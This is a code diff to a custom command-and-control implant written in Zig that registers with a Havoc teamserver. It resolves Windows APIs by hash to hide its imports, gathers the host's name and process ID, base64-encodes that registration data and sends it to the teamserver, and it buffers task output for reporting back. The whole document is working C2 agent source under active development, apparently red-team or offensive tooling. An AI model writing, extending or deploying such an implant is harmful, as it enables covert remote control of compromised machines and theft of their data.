@@ -7,8 +7,20 @@ const client = @import("client.zig");
 const dbg = common.dbg;
 
 pub var registered_agent_id_str: [4]u8 = undefined;
-pub var task_output_buffer: [32768]u8 = undefined;
-pub var task_output_len: usize = 0;
+
+// Dynamic buffer for task output (Unmanaged pattern in Zig 0.16.0)
+// CRITICAL: This buffer MUST use a stable allocator (page_allocator) 
+// because it persists across multiple loop iterations.
+pub var task_output_buffer: std.ArrayList(u8) = std.ArrayList(u8).empty;
+var task_output_initialized: bool = false;
+
+pub fn init_havoc(allocator: std.mem.Allocator) void {
+    _ = allocator;
+    if (!task_output_initialized) {
+        task_output_buffer = std.ArrayList(u8).empty;
+        task_output_initialized = true;
+    }
+}
 
 pub fn get_random_string(out: *[4]u8) void {
     const system_time_ptr = @as(*const [2]u32, @ptrFromInt(0x7FFE0008));
@@ -23,12 +35,14 @@ pub fn get_random_string(out: *[4]u8) void {
 }
 
 pub fn registerAgent(allocator: std.mem.Allocator) !bool {
+    init_havoc(allocator);
     dbg("Registering Agent with Havoc Teamserver...", .{});
+    dbg("Agent ID: {s}", .{registered_agent_id_str});
 
     // 1. Resolve APIs
-    const getpid: defs.KERNEL32.GET_CURRENT_PROCESS_ID = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_GETCURRENTPROCESSID) orelse return false);
-    const gethostname: defs.KERNEL32.GET_COMPUTER_NAME_W = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_GETCOMPUTERNAMEW) orelse return false);
-    
+    const getpid: defs.KERNEL32.GET_CURRENT_PROCESS_ID = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_GETCURRENTPROCESSID) orelse return error.ApiResolutionFailed);
+    const gethostname: defs.KERNEL32.GET_COMPUTER_NAME_W = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_GETCOMPUTERNAMEW) orelse return error.ApiResolutionFailed);
+
     // 2. Get Metadata
     var pid_str_buf: [16]u8 = undefined;
     const pid_str = try std.fmt.bufPrint(&pid_str_buf, "{d}", .{getpid()});
@@ -49,6 +63,8 @@ pub fn registerAgent(allocator: std.mem.Allocator) !bool {
     }
     const hostname = if (hostname_len > 0) hostname_utf8[0..hostname_len] else "ZIG-STATION";
 
+    dbg("Hostname: {s}", .{hostname});
+
     const RegisterData = struct {
         AgentID: []const u8,
         Hostname: []const u8,
@@ -67,17 +83,24 @@ pub fn registerAgent(allocator: std.mem.Allocator) !bool {
     };
 
     const reg_data = RegisterData{
-        .AgentID = &registered_agent_id_str,
+        .AgentID = registered_agent_id_str[0..],
         .Hostname = hostname,
         .Username = "ADMIN",
         .InternalIP = "192.168.1.50",
         .@"Process ID" = pid_str,
     };
 
+    // Use transient allocator for local JSON buffers
     var data_buf: [2048]u8 = undefined;
     var data_w = std.Io.Writer.fixed(&data_buf);
     try std.json.Stringify.value(reg_data, .{}, &data_w);
     const data_json = data_w.buffered();
+
+    const encoder = std.base64.standard.Encoder;
+    const b64_len = encoder.calcSize(data_json.len);
+    const b64_buf = try allocator.alloc(u8, b64_len);
+    defer allocator.free(b64_buf);
+    const b64_data = encoder.encode(b64_buf, data_json);
 
     const HavocRequest = struct {
         task: []const u8,
@@ -86,7 +109,7 @@ pub fn registerAgent(allocator: std.mem.Allocator) !bool {
 
     var req_buf: [4096]u8 = undefined;
     var req_w = std.Io.Writer.fixed(&req_buf);
-    try std.json.Stringify.value(HavocRequest{ .task = "register", .data = data_json }, .{}, &req_w);
+    try std.json.Stringify.value(HavocRequest{ .task = "register", .data = b64_data }, .{}, &req_w);
     const req_json = req_w.buffered();
 
     var final_packet = std.ArrayList(u8).empty;
@@ -101,21 +124,22 @@ pub fn registerAgent(allocator: std.mem.Allocator) !bool {
     try final_packet.appendSlice(allocator, &registered_agent_id_str);
     try final_packet.appendSlice(allocator, req_json);
 
-    const response = try client.sendHavocRequest(allocator, final_packet.items);
-    if (response) |res| {
-        dbg("Havoc Registration attempt. Server returned: {s}", .{res});
-        const success = std.mem.indexOf(u8, res, "registered") != null;
-        allocator.free(res);
-        return success;
-    }
-
-    return false;
+    const response = client.sendHavocRequest(allocator, final_packet.items) catch |err| {
+        dbg("Havoc Registration request failed: {any}", .{err});
+        return false;
+    };
+    
+    defer allocator.free(response);
+    dbg("Havoc Registration attempt. Server returned: {s}", .{response});
+    const success = std.mem.indexOf(u8, response, "registered") != null;
+    return success;
 }
 
 pub fn reportTaskOutput(allocator: std.mem.Allocator, task_id: u32, output: []const u8) !void {
     _ = allocator;
     _ = task_id;
-    const copy_len = @min(output.len, task_output_buffer.len - task_output_len);
-    std.mem.copyForwards(u8, task_output_buffer[task_output_len..], output[0..copy_len]);
-    task_output_len += copy_len;
+    if (!task_output_initialized) return error.NotInitialized;
+    
+    // CRITICAL: Always use page_allocator for the global persistent buffer
+    try task_output_buffer.appendSlice(std.heap.page_allocator, output);
 }
